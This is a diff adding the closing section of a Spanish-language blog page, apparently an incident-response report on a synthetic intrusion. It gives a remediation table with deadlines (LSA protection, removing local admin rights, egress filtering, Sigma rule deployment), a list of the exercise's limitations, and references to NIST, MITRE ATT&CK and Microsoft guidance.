+</tr>
+<tr>
+<td>Un correo de un dominio parecido llegó a la bandeja</td>
+<td>Alerta de dominios parecidos a proveedores y cuarentena de <code>.docm</code> externos</td>
+<td>14 días</td>
+</tr>
+<tr>
+<td>La usuaria era administradora local</td>
+<td>Retirar privilegios locales; LAPS para la cuenta de administrador local</td>
+<td>30 días</td>
+</tr>
+<tr>
+<td>Una cuenta privilegiada dejó credenciales en un puesto</td>
+<td>Modelo de niveles: cuentas de soporte solo en estaciones de administración</td>
+<td>30 días</td>
+</tr>
+<tr>
+<td>Se pudo volcar LSASS</td>
+<td>Activar la protección de LSA (RunAsPPL), Credential Guard y la regla ASR de LSASS</td>
+<td>30 días</td>
+</tr>
+<tr>
+<td>El servidor de ficheros salía a internet</td>
+<td>Denegar la salida de servidores salvo destinos aprobados</td>
+<td>14 días</td>
+</tr>
+<tr>
+<td>Solo una regla vio el ataque, y tarde</td>
+<td>Desplegar las 10 reglas Sigma y las 2 correlaciones de este informe</td>
+<td>7 días</td>
+</tr>
+</tbody>
+</table></div>
+<h2 id="limitaciones">Limitaciones</h2>
+<ul>
+<li>Los datos son sintéticos: el ruido es más limpio que el de una red real, donde estas reglas generarían falsos positivos que habría que ajustar.</li>
+<li>No se dispone de la memoria ni del disco de los equipos: el análisis del implante <code>updsvc.exe</code> queda fuera de alcance.</li>
+<li>El evaluador Sigma del script cubre un subconjunto del estándar (modificadores <code>contains</code>, <code>startswith</code>, <code>endswith</code>, <code>all</code> y condiciones con <code>and</code>, <code>or</code>, <code>not</code>, <code>1 of</code> y <code>all of</code>).</li>
+</ul>
+<h2 id="referencias">Referencias</h2>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://csrc.nist.gov/pubs/sp/800/61/r3/final">NIST SP 800-61 Rev. 3: Incident Response Recommendations and Considerations for Cybersecurity Risk Management</a></li>
+<li><a target="_blank" rel="noopener" href="https://attack.mitre.org/">MITRE ATT&amp;CK</a></li>
+<li><a target="_blank" rel="noopener" href="https://github.com/SigmaHQ/sigma-specification">Sigma: especificación de reglas</a></li>
+<li><a target="_blank" rel="noopener" href="https://learn.microsoft.com/en-us/defender-endpoint/attack-surface-reduction-rules-reference">Microsoft: reglas de reducción de la superficie de ataque (ASR)</a></li>
+<li><a target="_blank" rel="noopener" href="https://learn.microsoft.com/windows-server/security/credentials-protection-and-management/configuring-additional-lsa-protection">Microsoft: protección adicional de LSA</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.rfc-editor.org/rfc/rfc5737">RFC 5737: direcciones IPv4 reservadas para documentación</a></li>
+</ul>
+    </article>
+    <p class="foot"><a href="../../">cd ~</a> · <a href="#">volver arriba</a></p>
+  </main>
+</div>
+</div>
+<script src="../../js/terminal.js"></script>
+</body>
+</html>
